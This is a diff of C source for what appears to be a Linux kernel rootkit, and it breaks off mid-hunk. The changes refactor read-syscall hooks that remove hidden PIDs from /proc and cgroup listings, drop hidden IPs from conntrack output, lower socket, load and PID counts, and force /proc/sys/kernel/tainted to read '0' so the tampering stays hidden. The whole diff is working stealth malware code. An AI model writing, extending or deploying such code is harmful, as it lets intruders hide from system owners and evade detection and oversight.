@@ -725,71 +725,73 @@ static notrace bool is_proc_children_file(struct file *file)
     return true;
 }
 
-static notrace ssize_t filter_proc_children_pids(char __user *user_buf, ssize_t bytes_read)
+static notrace ssize_t filter_proc_children_kbuf(char *kernel_buf,
+                                                 ssize_t bytes_read,
+                                                 char *out_buf,
+                                                 size_t out_sz)
 {
-    char *kernel_buf, *out_buf;
     ssize_t out_len = 0;
     char *p, tok[16];
     int tok_len, pid;
 
-    if (bytes_read <= 0 || !user_buf)
+    if (!kernel_buf || !out_buf || bytes_read <= 0)
         return bytes_read;
-
-    kernel_buf = kmalloc(bytes_read + 1, GFP_ATOMIC);
-    if (!kernel_buf)
-        return bytes_read;
-
-    if (copy_from_user(kernel_buf, user_buf, bytes_read)) {
-        kfree(kernel_buf);
-        return bytes_read;
-    }
-    kernel_buf[bytes_read] = '\0';
-
-    out_buf = kzalloc(bytes_read + 1, GFP_ATOMIC);
-    if (!out_buf) {
-        kfree(kernel_buf);
-        return bytes_read;
-    }
-
     p = kernel_buf;
     while (*p) {
         while (*p == ' ' || *p == '\t' || *p == '\n' || *p == '\r')
             p++;
         if (*p == '\0')
             break;
-
         tok_len = 0;
         while (*p >= '0' && *p <= '9' && tok_len < (int)sizeof(tok) - 1)
             tok[tok_len++] = *p++;
         tok[tok_len] = '\0';
-
         if (tok_len == 0)
             break;
-
         if (kstrtoint(tok, 10, &pid) == 0 &&
             !is_pid_hidden(pid) && !is_child_pid(pid) && !pid_is_thread(pid)) {
-            if (out_len > 0)
+            int n;
+            if (out_len > 0 && (size_t)out_len + 1 < out_sz)
                 out_buf[out_len++] = ' ';
-            out_len += snprintf(out_buf + out_len,
-                                bytes_read + 1 - out_len, "%d", pid);
+            n = snprintf(out_buf + out_len, out_sz - (size_t)out_len,
+                         "%d", pid);
+            if (n > 0 && (size_t)(out_len + n) < out_sz)
+                out_len += n;
         }
     }
-
-    if (out_len > 0 && out_len < bytes_read)
+    if (out_len > 0 && out_len < bytes_read && (size_t)out_len + 1 < out_sz)
         out_buf[out_len++] = '\n';
+    if (out_len > 0)
+        out_buf[out_len] = '\0';
+    return out_len;
+}
 
-    if (clear_user(user_buf, bytes_read)) {
+static notrace ssize_t filter_proc_children_pids(char __user *user_buf, ssize_t bytes_read)
+{
+    char *kernel_buf, *out_buf;
+    ssize_t out_len;
+
+    if (bytes_read <= 0 || !user_buf)
+        return bytes_read;
+    kernel_buf = kmalloc(bytes_read + 1, GFP_ATOMIC);
+    if (!kernel_buf)
+        return bytes_read;
+    if (copy_from_user(kernel_buf, user_buf, bytes_read)) {
         kfree(kernel_buf);
-        kfree(out_buf);
         return bytes_read;
     }
-
-    if (out_len > 0 && copy_to_user(user_buf, out_buf, out_len)) {
+    kernel_buf[bytes_read] = '\0';
+    out_buf = kzalloc(bytes_read + 1, GFP_ATOMIC);
+    if (!out_buf) {
         kfree(kernel_buf);
-        kfree(out_buf);
         return bytes_read;
     }
-
+    out_len = filter_proc_children_kbuf(kernel_buf, bytes_read, out_buf,
+                                        bytes_read + 1);
+    if (clear_user(user_buf, bytes_read) ||
+        (out_len > 0 && copy_to_user(user_buf, out_buf, out_len))) {
+        out_len = bytes_read;
+    }
     kfree(kernel_buf);
     kfree(out_buf);
     return out_len;
@@ -806,51 +808,32 @@ static notrace bool is_procfs_file(struct file *file)
            strcmp(sb->s_type->name, "proc") == 0;
 }
 
-static notrace ssize_t filter_proc_json_tasks(char __user *user_buf, ssize_t bytes_read)
+static notrace ssize_t filter_json_kbuf(char *buf, ssize_t bytes_read)
 {
-    char *buf;
-    ssize_t new_len;
+    ssize_t new_len = bytes_read;
     int i;
     int snap[MAX_HIDDEN_PIDS];
     int snap_count;
 
-    if (bytes_read <= 0 || !user_buf)
+    if (!buf || bytes_read <= 0)
         return bytes_read;
-
     snap_count = hidden_pids_snapshot(snap, MAX_HIDDEN_PIDS);
     if (snap_count <= 0)
         return bytes_read;
 
-    if (bytes_read > MAX_CAP)
-        bytes_read = MAX_CAP;
-
-    buf = kvmalloc(bytes_read + 1, GFP_KERNEL);
-    if (!buf)
-        return bytes_read;
-
-    if (copy_from_user(buf, user_buf, bytes_read)) {
-        kvfree(buf);
-        return bytes_read;
-    }
-    buf[bytes_read] = '\0';
-    new_len = bytes_read;
-
     for (i = 0; i < snap_count; i++) {
         char needle[32];
-        int  needle_len;
+        int needle_len;
         char *p, *end;
 
         needle_len = snprintf(needle, sizeof(needle), "{\"pid\":%d,", snap[i]);
         if (needle_len <= 0 || needle_len >= (int)sizeof(needle))
             continue;
-
-        p   = buf;
+        p = buf;
         end = buf + new_len;
-
         while (p < end) {
-            char   *match = NULL;
-            char   *obj_end;
-            size_t  j, remaining;
+            char *match = NULL, *obj_end;
+            size_t j, remaining;
 
             remaining = (size_t)(end - p);
             for (j = 0; j + (size_t)needle_len <= remaining; j++) {
@@ -861,40 +844,55 @@ static notrace ssize_t filter_proc_json_tasks(char __user *user_buf, ssize_t byt
             }
             if (!match)
                 break;
-
             obj_end = match + needle_len;
             while (obj_end < end && *obj_end != '}')
                 obj_end++;
             if (obj_end >= end)
                 break;
             obj_end++;
-
             {
-                char   *rm_start = match;
-                char   *rm_end   = obj_end;
-                size_t  tail;
+                char *rm_start = match;
+                char *rm_end = obj_end;
+                size_t tail;
 
                 if (rm_start > buf && *(rm_start - 1) == ',')
                     rm_start--;
                 else if (rm_end < end && *rm_end == ',')
                     rm_end++;
-
-                tail     = (size_t)(end - rm_end);
+                tail = (size_t)(end - rm_end);
                 memmove(rm_start, rm_end, tail);
                 new_len -= (ssize_t)(rm_end - rm_start);
-                end      = buf + new_len;
-                p        = rm_start;
+                end = buf + new_len;
+                p = rm_start;
             }
         }
     }
+    buf[new_len] = '\0';
+    return new_len;
+}
 
-    if (new_len != bytes_read) {
-        if (copy_to_user(user_buf, buf, new_len)) {
-            kvfree(buf);
-            return bytes_read;
-        }
+static notrace ssize_t filter_proc_json_tasks(char __user *user_buf, ssize_t bytes_read)
+{
+    char *buf;
+    ssize_t new_len;
+
+    if (bytes_read <= 0 || !user_buf)
+        return bytes_read;
+    if (bytes_read > MAX_CAP)
+        bytes_read = MAX_CAP;
+    buf = kvmalloc(bytes_read + 1, GFP_KERNEL);
+    if (!buf)
+        return bytes_read;
+    if (copy_from_user(buf, user_buf, bytes_read)) {
+        kvfree(buf);
+        return bytes_read;
     }
-
+    buf[bytes_read] = '\0';
+    new_len = filter_json_kbuf(buf, bytes_read);
+    if (new_len != bytes_read && copy_to_user(user_buf, buf, new_len)) {
+        kvfree(buf);
+        return bytes_read;
+    }
     kvfree(buf);
     return new_len;
 }
@@ -944,39 +942,49 @@ static notrace bool is_nf_conntrack_count_file(struct file *file)
     return true;
 }
 
-static notrace ssize_t rewrite_conntrack_count(char __user *user_buf,
-                                                ssize_t bytes_read)
+static notrace bool filter_conntrack_count_kbuf(char *buf, ssize_t bytes_read,
+                                                char *out, size_t outsz,
+                                                ssize_t *new_len)
 {
     int delta = nch_conntrack_hidden_delta();
-    char kbuf[24];
-    long val;
+    long val, new_val;
     char *end;
-    long new_val;
     int len;
 
-    if (delta <= 0 || bytes_read <= 0 || bytes_read >= (ssize_t)sizeof(kbuf))
-        return bytes_read;
-
-    if (copy_from_user(kbuf, user_buf, bytes_read) != 0)
-        return bytes_read;
-    kbuf[bytes_read] = '\0';
-
-    val = simple_strtol(kbuf, &end, 10);
-    if (end == kbuf)
-        return bytes_read;
-
+    if (!buf || !out || !new_len || delta <= 0 ||
+        bytes_read <= 0 || bytes_read >= 24)
+        return false;
+    val = simple_strtol(buf, &end, 10);
+    if (end == buf)
+        return false;
     new_val = val - delta;
     if (new_val < 0)
         new_val = 0;
+    len = snprintf(out, outsz, "%ld\n", new_val);
+    if (len <= 0 || (size_t)len >= outsz || len > bytes_read)
+        return false;
+    memcpy(buf, out, (size_t)len);
+    *new_len = (ssize_t)len;
+    return true;
+}
 
-    len = snprintf(kbuf, sizeof(kbuf), "%ld\n", new_val);
-    if (len <= 0 || (size_t)len >= sizeof(kbuf))
+static notrace ssize_t rewrite_conntrack_count(char __user *user_buf,
+                                                ssize_t bytes_read)
+{
+    char kbuf[24], out[24];
+    ssize_t new_len;
+
+    if (bytes_read <= 0 || bytes_read >= (ssize_t)sizeof(kbuf) || !user_buf)
         return bytes_read;
-
-    if (copy_to_user(user_buf, kbuf, len) != 0)
+    if (copy_from_user(kbuf, user_buf, bytes_read) != 0)
         return bytes_read;
-
-    return (ssize_t)len;
+    kbuf[bytes_read] = '\0';
+    if (!filter_conntrack_count_kbuf(kbuf, bytes_read, out, sizeof(out),
+                                     &new_len))
+        return bytes_read;
+    if (copy_to_user(user_buf, kbuf, (size_t)new_len) != 0)
+        return bytes_read;
+    return new_len;
 }
 
 static notrace bool is_proc_loadavg_file(struct file *file)
@@ -1027,70 +1035,71 @@ static notrace bool is_proc_sockstat6_file(struct file *file)
  * (marked in hiding_tcp.c __inet_hash/inet_unhash), so subtract the matching
  * family count from the inuse field only. Never walk socket tables here: the
  * read path runs with the socket table lock held (3.10 armed hung that way). */
-static notrace ssize_t filter_sockstat_output_ex(char __user *user_buf,
-                                                ssize_t bytes_read,
-                                                const char *key,
-                                                int hidden)
+static notrace bool filter_sockstat_kbuf(char *buf, ssize_t bytes_read,
+                                         const char *key, int hidden,
+                                         ssize_t *out_len)
 {
-    char *buf, *out, *p, *q;
+    char *p, *q;
     char num[12];
-    ssize_t out_len;
     int inuse, new_inuse, nlen;
-    size_t prefix, rest, keylen;
+    size_t prefix, rest, keylen, oldlen;
 
-    if (bytes_read <= 0 || !user_buf)
-        return bytes_read;
-    if (hidden <= 0)
-        return bytes_read;
+    if (!buf || bytes_read <= 0 || hidden <= 0)
+        return false;
     keylen = strlen(key);
-    buf = kmalloc(bytes_read + 1, GFP_ATOMIC);
-    out = kmalloc(bytes_read + 1, GFP_ATOMIC);
-    if (!buf || !out) {
-        kfree(buf);
-        kfree(out);
-        return bytes_read;
-    }
-    if (copy_from_user(buf, user_buf, bytes_read)) {
-        kfree(buf);
-        kfree(out);
-        return bytes_read;
-    }
-    buf[bytes_read] = '\0';
     p = strstr(buf, key);
-    if (!p) {
-        kfree(buf);
-        kfree(out);
-        return bytes_read;
-    }
+    if (!p)
+        return false;
     p += keylen;
     q = p;
     while (*q >= '0' && *q <= '9')
         q++;
-    if (q == p) {
-        kfree(buf);
-        kfree(out);
-        return bytes_read;
-    }
+    if (q == p)
+        return false;
     inuse = nch_parse_uint(p, q);
     new_inuse = inuse - hidden;
     if (new_inuse < 0)
         new_inuse = 0;
     nlen = snprintf(num, sizeof(num), "%d", new_inuse);
+    if (nlen <= 0)
+        return false;
+    oldlen = (size_t)(q - p);
     prefix = (size_t)(p - buf);
     rest = (size_t)(bytes_read - (q - buf));
-    if (nlen <= 0 || prefix + (size_t)nlen + rest > (size_t)bytes_read) {
+    if (prefix + (size_t)nlen + rest > (size_t)bytes_read)
+        return false;
+    if ((size_t)nlen != oldlen)
+        memmove(p + nlen, q, rest);
+    memcpy(p, num, (size_t)nlen);
+    buf[prefix + (size_t)nlen + rest] = '\0';
+    *out_len = (ssize_t)(prefix + (size_t)nlen + rest);
+    return true;
+}
+
+static notrace ssize_t filter_sockstat_output_ex(char __user *user_buf,
+                                                ssize_t bytes_read,
+                                                const char *key,
+                                                int hidden)
+{
+    char *buf;
+    ssize_t out_len;
+
+    if (bytes_read <= 0 || !user_buf || hidden <= 0)
+        return bytes_read;
+    buf = kmalloc(bytes_read + 1, GFP_ATOMIC);
+    if (!buf)
+        return bytes_read;
+    if (copy_from_user(buf, user_buf, bytes_read)) {
         kfree(buf);
-        kfree(out);
         return bytes_read;
     }
-    memcpy(out, buf, prefix);
-    memcpy(out + prefix, num, (size_t)nlen);
-    memcpy(out + prefix + nlen, q, rest);
-    out_len = (ssize_t)(prefix + (size_t)nlen + rest);
-    if (copy_to_user(user_buf, out, (size_t)out_len) != 0)
-        out_len = bytes_read;
+    buf[bytes_read] = '\0';
+    if (!filter_sockstat_kbuf(buf, bytes_read, key, hidden, &out_len) ||
+        copy_to_user(user_buf, buf, (size_t)out_len) != 0) {
+        kfree(buf);
+        return bytes_read;
+    }
     kfree(buf);
-    kfree(out);
     return out_len;
 }
 
@@ -1132,34 +1141,20 @@ static notrace int nch_sanitize_last_pid(int v)
     return v;
 }
 
-/* /proc/loadavg: subtract live hidden tasks from running/total and replace
- * a hidden last_pid with the nearest visible PID. */
-static notrace ssize_t filter_loadavg_output(char __user *user_buf,
-                                             ssize_t bytes_read)
+/* /proc/loadavg: subtract live hidden tasks from total and replace a hidden
+ * last_pid with the nearest visible PID. Kernel-buffer core for readv too. */
+static notrace bool filter_loadavg_kbuf(char *buf, ssize_t bytes_read,
+                                        char *out, size_t outsz,
+                                        ssize_t *new_len)
 {
-    char *buf, *out;
     char *p, *tok4, *slash, *tok5, *end;
-    ssize_t new_len;
+    ssize_t n;
     int hidden, running, total, last, i;
 
-    if (bytes_read <= 0 || !user_buf)
-        return bytes_read;
+    if (!buf || !out || !new_len || bytes_read <= 0)
+        return false;
     if (hidden_count <= 0 && child_count <= 0)
-        return bytes_read;
-
-    buf = kmalloc(bytes_read + 1, GFP_ATOMIC);
-    out = kmalloc(bytes_read + 1, GFP_ATOMIC);
-    if (!buf || !out) {
-        kfree(buf);
-        kfree(out);
-        return bytes_read;
-    }
-    if (copy_from_user(buf, user_buf, bytes_read)) {
-        kfree(buf);
-        kfree(out);
-        return bytes_read;
-    }
-    buf[bytes_read] = '\0';
+        return false;
 
     p = buf;
     for (i = 0; i < 3; i++) {
@@ -1173,11 +1168,8 @@ static notrace ssize_t filter_loadavg_output(char __user *user_buf,
         p++;
     end = p;
     slash = memchr(tok4, '/', end - tok4);
-    if (!slash) {
-        kfree(buf);
-        kfree(out);
-        return bytes_read;
-    }
+    if (!slash)
+        return false;
     running = nch_parse_uint(tok4, slash);
     total = nch_parse_uint(slash + 1, end);
     while (*p == ' ')
@@ -1193,40 +1185,34 @@ static notrace ssize_t filter_loadavg_output(char __user *user_buf,
             total -= hidden;
         else
             total = 0;
+        if (running > total)
+            running = total;
     }
     last = nch_sanitize_last_pid(last);
 
-    new_len = tok4 - buf;
-    memcpy(out, buf, new_len);
-    new_len += snprintf(out + new_len, bytes_read + 1 - new_len,
-                        "%d/%d %d\n", running, total, last);
-    if (new_len <= 0 || new_len > bytes_read) {
-        kfree(buf);
-        kfree(out);
-        return bytes_read;
-    }
-    if (copy_to_user(user_buf, out, new_len)) {
-        kfree(buf);
-        kfree(out);
-        return bytes_read;
-    }
-    kfree(buf);
-    kfree(out);
-    return new_len;
+    n = tok4 - buf;
+    if (n <= 0 || (size_t)n >= outsz)
+        return false;
+    memcpy(out, buf, (size_t)n);
+    n += snprintf(out + n, outsz - (size_t)n, "%d/%d %d\n",
+                  running, total, last);
+    if (n <= 0 || (size_t)n > outsz || n > bytes_read)
+        return false;
+    memcpy(buf, out, (size_t)n);
+    *new_len = n;
+    return true;
 }
 
-/* /proc/sys/kernel/ns_last_pid: never report a hidden PID. */
-static notrace ssize_t filter_ns_last_pid_output(char __user *user_buf,
-                                                 ssize_t bytes_read)
+static notrace ssize_t filter_loadavg_output(char __user *user_buf,
+                                             ssize_t bytes_read)
 {
     char *buf, *out;
-    int val, new_val, len;
+    ssize_t new_len;
 
     if (bytes_read <= 0 || !user_buf)
         return bytes_read;
     if (hidden_count <= 0 && child_count <= 0)
         return bytes_read;
-
     buf = kmalloc(bytes_read + 1, GFP_ATOMIC);
     out = kmalloc(bytes_read + 1, GFP_ATOMIC);
     if (!buf || !out) {
@@ -1240,22 +1226,73 @@ static notrace ssize_t filter_ns_last_pid_output(char __user *user_buf,
         return bytes_read;
     }
     buf[bytes_read] = '\0';
-    if (buf[0] < '0' || buf[0] > '9') {
-        kfree(buf);
-        kfree(out);
-        return bytes_read;
-    }
-    val = nch_parse_uint(buf, buf + bytes_read);
-    new_val = nch_sanitize_last_pid(val);
-    len = snprintf(out, bytes_read + 1, "%d\n", new_val);
-    if (len <= 0 || len > bytes_read || copy_to_user(user_buf, out, len)) {
+    if (!filter_loadavg_kbuf(buf, bytes_read, out, bytes_read + 1, &new_len) ||
+        copy_to_user(user_buf, buf, (size_t)new_len) != 0) {
         kfree(buf);
         kfree(out);
         return bytes_read;
     }
     kfree(buf);
     kfree(out);
-    return len;
+    return new_len;
+}
+
+/* /proc/sys/kernel/ns_last_pid: never report a hidden PID. */
+static notrace bool filter_ns_last_pid_kbuf(char *buf, ssize_t bytes_read,
+                                            char *out, size_t outsz,
+                                            ssize_t *new_len)
+{
+    int val, new_val, len;
+
+    if (!buf || !out || !new_len || bytes_read <= 0)
+        return false;
+    if (hidden_count <= 0 && child_count <= 0)
+        return false;
+    if (buf[0] < '0' || buf[0] > '9')
+        return false;
+    val = nch_parse_uint(buf, buf + bytes_read);
+    new_val = nch_sanitize_last_pid(val);
+    len = snprintf(out, outsz, "%d\n", new_val);
+    if (len <= 0 || (size_t)len > outsz || len > bytes_read)
+        return false;
+    memcpy(buf, out, (size_t)len);
+    *new_len = len;
+    return true;
+}
+
+static notrace ssize_t filter_ns_last_pid_output(char __user *user_buf,
+                                                 ssize_t bytes_read)
+{
+    char *buf, *out;
+    ssize_t new_len;
+
+    if (bytes_read <= 0 || !user_buf)
+        return bytes_read;
+    if (hidden_count <= 0 && child_count <= 0)
+        return bytes_read;
+    buf = kmalloc(bytes_read + 1, GFP_ATOMIC);
+    out = kmalloc(bytes_read + 1, GFP_ATOMIC);
+    if (!buf || !out) {
+        kfree(buf);
+        kfree(out);
+        return bytes_read;
+    }
+    if (copy_from_user(buf, user_buf, bytes_read)) {
+        kfree(buf);
+        kfree(out);
+        return bytes_read;
+    }
+    buf[bytes_read] = '\0';
+    if (!filter_ns_last_pid_kbuf(buf, bytes_read, out, bytes_read + 1,
+                                 &new_len) ||
+        copy_to_user(user_buf, buf, (size_t)new_len) != 0) {
+        kfree(buf);
+        kfree(out);
+        return bytes_read;
+    }
+    kfree(buf);
+    kfree(out);
+    return new_len;
 }
 
 static notrace bool line_contains_hidden_ip(const char *line)
@@ -1270,21 +1307,57 @@ static notrace bool line_contains_hidden_ip(const char *line)
     return (strstr(line, ip_str) != NULL);
 }
 
+static notrace ssize_t filter_conntrack_kbuf(char *kernel_buf,
+                                             ssize_t bytes_read,
+                                             char *filtered_buf,
+                                             size_t filtered_sz)
+{
+    char *line_start, *line_end;
+    size_t filtered_len = 0;
+
+    if (!kernel_buf || !filtered_buf || bytes_read <= 0)
+        return bytes_read;
+
+    line_start = kernel_buf;
+    while ((line_end = strchr(line_start, '\n'))) {
+        size_t line_len = line_end - line_start;
+        char saved = *line_end;
+
+        *line_end = '\0';
+        if (!line_contains_hidden_ip(line_start)) {
+            if (filtered_len + line_len + 1 < filtered_sz) {
+                memcpy(filtered_buf + filtered_len, line_start, line_len);
+                filtered_len += line_len;
+                filtered_buf[filtered_len++] = '\n';
+            }
+        }
+        *line_end = saved;
+        line_start = line_end + 1;
+    }
+    if (*line_start && !line_contains_hidden_ip(line_start)) {
+        size_t remaining = strlen(line_start);
+        if (filtered_len + remaining < filtered_sz) {
+            memcpy(filtered_buf + filtered_len, line_start, remaining);
+            filtered_len += remaining;
+        }
+    }
+    filtered_buf[filtered_len] = '\0';
+    return (ssize_t)filtered_len;
+}
+
 static notrace ssize_t filter_conntrack_output(char __user *user_buf, ssize_t bytes_read)
 {
-    char *kernel_buf, *filtered_buf, *line_start, *line_end;
-    size_t filtered_len = 0;
-    
+    char *kernel_buf, *filtered_buf;
+    ssize_t filtered_len;
+
     if (bytes_read <= 0 || !user_buf)
         return bytes_read;
-    
     if (bytes_read > MAX_CAP)
         bytes_read = MAX_CAP;
 
     kernel_buf = kvmalloc(bytes_read + 1, GFP_KERNEL);
     if (!kernel_buf)
         return bytes_read;
-
     if (copy_from_user(kernel_buf, user_buf, bytes_read)) {
         kvfree(kernel_buf);
         return bytes_read;
@@ -1296,45 +1369,12 @@ static notrace ssize_t filter_conntrack_output(char __user *user_buf, ssize_t by
         kvfree(kernel_buf);
         return bytes_read;
     }
-
-    line_start = kernel_buf;
-    while ((line_end = strchr(line_start, '\n'))) {
-        size_t line_len = line_end - line_start;
-        char saved = *line_end;
-        *line_end = '\0';
-        
-        if (!line_contains_hidden_ip(line_start)) {
-            if (filtered_len + line_len + 1 <= bytes_read) {
-                memcpy(filtered_buf + filtered_len, line_start, line_len);
-                filtered_len += line_len;
-                filtered_buf[filtered_len++] = '\n';
-            }
-        }
-        
-        *line_end = saved;
-        line_start = line_end + 1;
+    filtered_len = filter_conntrack_kbuf(kernel_buf, bytes_read, filtered_buf,
+                                         bytes_read + 1);
+    if (filtered_len > 0 &&
+        copy_to_user(user_buf, filtered_buf, (size_t)filtered_len)) {
+        filtered_len = bytes_read;
     }
-
-    if (*line_start && !line_contains_hidden_ip(line_start)) {
-        size_t remaining = strlen(line_start);
-        if (filtered_len + remaining <= bytes_read) {
-            memcpy(filtered_buf + filtered_len, line_start, remaining);
-            filtered_len += remaining;
-        }
-    }
-
-    if (filtered_len == 0) {
-        kvfree(kernel_buf);
-        kvfree(filtered_buf);
-        return 0;
-    }
-
-    if (copy_to_user(user_buf, filtered_buf, filtered_len)) {
-        kvfree(kernel_buf);
-        kvfree(filtered_buf);
-        return bytes_read;
-    }
-
     kvfree(kernel_buf);
     kvfree(filtered_buf);
     return filtered_len;
@@ -2076,19 +2116,85 @@ static notrace size_t filter_kernel_lines(char *buf, size_t len)
     return out;
 }
 
-/* Gather readv/preadv iovecs, filter the whole logical buffer, then scatter
- * the filtered bytes back. The old code only copied the first iovec and
- * ignored the rest, so multi-iovec reads leaked sensitive lines or wrote
- * orig_res bytes into a shorter first iovec. compat=true is the 8-byte
- * ia32 iovec layout (u32 base, u32 len). */
-static notrace ssize_t filter_iov_content(void __user *uiov, unsigned long iovcnt,
-                                          ssize_t orig_res, bool is_kmsg,
-                                          bool compat)
+static notrace bool is_special_proc_filter_file(struct file *file)
 {
-    void *iovbuf = NULL, *kbuf = NULL;
+    return is_proc_loadavg_file(file) ||
+           is_proc_ns_last_pid_file(file) ||
+           is_proc_sockstat_file(file) ||
+           is_proc_sockstat6_file(file) ||
+           is_cgroup_pid_file(file) ||
+           is_proc_children_file(file) ||
+           is_nf_conntrack_file(file) ||
+           is_nf_conntrack_count_file(file);
+}
+
+static notrace bool nch_read_needs_filter(struct file *file,
+                                          const char *filename)
+{
+    if (filename && should_filter_file(filename))
+        return true;
+    if (file && is_special_proc_filter_file(file))
+        return true;
+    return hidden_count > 0 && file && is_procfs_file(file);
+}
+
+static notrace ssize_t filter_special_kbuf(struct file *file, char *buf,
+                                           ssize_t bytes_read,
+                                           char *tmp, size_t tmpsz)
+{
+    ssize_t out_len = bytes_read;
+
+    if (is_proc_sockstat_file(file)) {
+        if (filter_sockstat_kbuf(buf, bytes_read, "TCP: inuse ",
+                                 nch_hidden_tcp_sock_count(), &out_len))
+            return out_len;
+        return bytes_read;
+    }
+    if (is_proc_sockstat6_file(file)) {
+        if (filter_sockstat_kbuf(buf, bytes_read, "TCP6: inuse ",
+                                 nch_hidden_tcp6_sock_count(), &out_len))
+            return out_len;
+        return bytes_read;
+    }
+    if (is_proc_loadavg_file(file)) {
+        if (filter_loadavg_kbuf(buf, bytes_read, tmp, tmpsz, &out_len))
+            return out_len;
+        return bytes_read;
+    }
+    if (is_proc_ns_last_pid_file(file)) {
+        if (filter_ns_last_pid_kbuf(buf, bytes_read, tmp, tmpsz, &out_len))
+            return out_len;
+        return bytes_read;
+    }
+    if (is_cgroup_pid_file(file))
+        return filter_hidden_pids_from_buffer(buf, bytes_read);
+    if (is_proc_children_file(file))
+        return filter_proc_children_kbuf(buf, bytes_read, tmp, tmpsz);
+    if (is_nf_conntrack_file(file))
+        return filter_conntrack_kbuf(buf, bytes_read, tmp, tmpsz);
+    if (is_nf_conntrack_count_file(file)) {
+        if (filter_conntrack_count_kbuf(buf, bytes_read, tmp, tmpsz, &out_len))
+            return out_len;
+        return bytes_read;
+    }
+    return bytes_read;
+}
+
+/* Gather readv/preadv iovecs, filter the whole logical buffer, then scatter
+ * the filtered bytes back. Handles both the line filters and the special
+ * procfs count/PID rewrites. atomic=true is used from kretprobe handlers
+ * (GFP_ATOMIC only); compat=true is the 8-byte ia32 iovec layout. */
+static notrace ssize_t filter_iov_content(struct file *file,
+                                          void __user *uiov, unsigned long iovcnt,
+                                          ssize_t orig_res, bool is_kmsg,
+                                          bool compat, bool atomic)
+{
+    void *iovbuf = NULL, *kbuf = NULL, *tmp = NULL;
     size_t total, esz, off = 0;
     unsigned long i;
     ssize_t ret = orig_res;
+    const char *filename = NULL;
+    bool special, generic_line;
 
     if (!uiov || orig_res <= 0 || iovcnt == 0 || iovcnt > 1024)
         return orig_res;
@@ -2097,17 +2203,30 @@ static notrace ssize_t filter_iov_content(void __user *uiov, unsigned long iovcn
     if (total > MAX_CAP)
         total = MAX_CAP;
     esz = compat ? 8 : sizeof(struct iovec);
+    special = file && is_special_proc_filter_file(file);
+    filename = (file && file->f_path.dentry) ?
+               file->f_path.dentry->d_name.name : NULL;
+    generic_line = filename && should_filter_file(filename);
 
-    iovbuf = kvmalloc(iovcnt * esz, GFP_KERNEL);
-    if (!iovbuf)
-        return orig_res;
-    if (copy_from_user(iovbuf, uiov, iovcnt * esz)) {
+    if (atomic) {
+        iovbuf = kmalloc(iovcnt * esz, GFP_ATOMIC);
+        kbuf = iovbuf ? kmalloc(total + 1, GFP_ATOMIC) : NULL;
+        tmp = kbuf ? kmalloc(total + 1, GFP_ATOMIC) : NULL;
+    } else {
+        iovbuf = kvmalloc(iovcnt * esz, GFP_KERNEL);
+        kbuf = iovbuf ? kvmalloc(total + 1, GFP_KERNEL) : NULL;
+        tmp = kbuf ? kvmalloc(total + 1, GFP_KERNEL) : NULL;
+    }
+    if (!iovbuf || !kbuf || !tmp) {
         kvfree(iovbuf);
+        kvfree(kbuf);
+        kvfree(tmp);
         return orig_res;
     }
-    kbuf = kvmalloc(total + 1, GFP_KERNEL);
-    if (!kbuf) {
+    if (copy_from_user(iovbuf, uiov, iovcnt * esz)) {
         kvfree(iovbuf);
+        kvfree(kbuf);
+        kvfree(tmp);
         return orig_res;
     }
 
@@ -2135,23 +2254,33 @@ static notrace ssize_t filter_iov_content(void __user *uiov, unsigned long iovcn
             n = total - off;
         if (copy_from_user((char *)kbuf + off,
                            (void __user *)(unsigned long)base, n)) {
-            kvfree(kbuf);
             kvfree(iovbuf);
+            kvfree(kbuf);
+            kvfree(tmp);
             return orig_res;
         }
         off += n;
     }
     if (off < total) {
-        kvfree(kbuf);
         kvfree(iovbuf);
+        kvfree(kbuf);
+        kvfree(tmp);
         return orig_res;
     }
     ((char *)kbuf)[total] = '\0';
 
-    if (is_kmsg) {
-        ret = line_contains_sensitive_info((char *)kbuf) ? 0 : (ssize_t)total;
+    if (special) {
+        ret = filter_special_kbuf(file, (char *)kbuf, (ssize_t)total,
+                                  (char *)tmp, total + 1);
+    } else if (generic_line) {
+        if (is_kmsg)
+            ret = line_contains_sensitive_info((char *)kbuf) ? 0 : (ssize_t)total;
+        else
+            ret = (ssize_t)filter_kernel_lines((char *)kbuf, total);
+    } else if (hidden_count > 0 && file && is_procfs_file(file)) {
+        ret = filter_json_kbuf((char *)kbuf, (ssize_t)total);
     } else {
-        ret = (ssize_t)filter_kernel_lines((char *)kbuf, total);
+        ret = (ssize_t)total;
     }
     if (ret > 0) {
         size_t out_off = 0, remain = (size_t)ret;
@@ -2188,8 +2317,9 @@ static notrace ssize_t filter_iov_content(void __user *uiov, unsigned long iovcn
         if (ret > 0 && remain)
             ret = -EFAULT;
     }
-    kvfree(kbuf);
     kvfree(iovbuf);
+    kvfree(kbuf);
+    kvfree(tmp);
     return ret;
 }
 
@@ -2530,14 +2660,6 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
         return filter_proc_children_pids(user_buf, orig_res);
     }
 
-    if (hidden_count > 0 && is_procfs_file(file)) {
-        orig_res = orig_read(regs);
-        fput(file);
-        if (orig_res > 0)
-            return filter_proc_json_tasks(user_buf, orig_res);
-        return orig_res;
-    }
-
     if (is_nf_conntrack_file(file)) {
         orig_res = orig_read(regs);
         fput(file);
@@ -2615,6 +2737,13 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
         filename = file->f_path.dentry->d_name.name;
 
     if (!should_filter_file(filename)) {
+        if (hidden_count > 0 && is_procfs_file(file)) {
+            orig_res = orig_read(regs);
+            fput(file);
+            if (orig_res <= 0)
+                return orig_res;
+            return filter_proc_json_tasks(user_buf, orig_res);
+        }
         fput(file);
         return orig_read(regs);
     }
@@ -2756,6 +2885,21 @@ static notrace asmlinkage ssize_t hook_read_ia32(const struct pt_regs *regs) {
         }
     }
 
+    {
+        const char *tname = file->f_path.dentry ?
+                            file->f_path.dentry->d_name.name : NULL;
+        if (tname && strcmp(tname, "tainted") == 0) {
+            static const char taint_zero32[] = "0\n";
+            size_t zlen;
+            if (file->f_pos > 0) { fput(file); return 0; }
+            zlen = min_t(size_t, count, sizeof(taint_zero32) - 1);
+            file->f_pos += (loff_t)zlen;
+            fput(file);
+            if (copy_to_user(user_buf, taint_zero32, zlen) == 0)
+                return (ssize_t)zlen;
+            return orig_read_ia32(regs);
+        }
+    }
     if (is_proc_loadavg_file(file)) {
         orig_res = orig_read_ia32(regs);
         fput(file);
@@ -2807,6 +2951,13 @@ static notrace asmlinkage ssize_t hook_read_ia32(const struct pt_regs *regs) {
             return orig_res;
         return filter_conntrack_output(user_buf, orig_res);
     }
+    if (is_nf_conntrack_count_file(file)) {
+        orig_res = orig_read_ia32(regs);
+        fput(file);
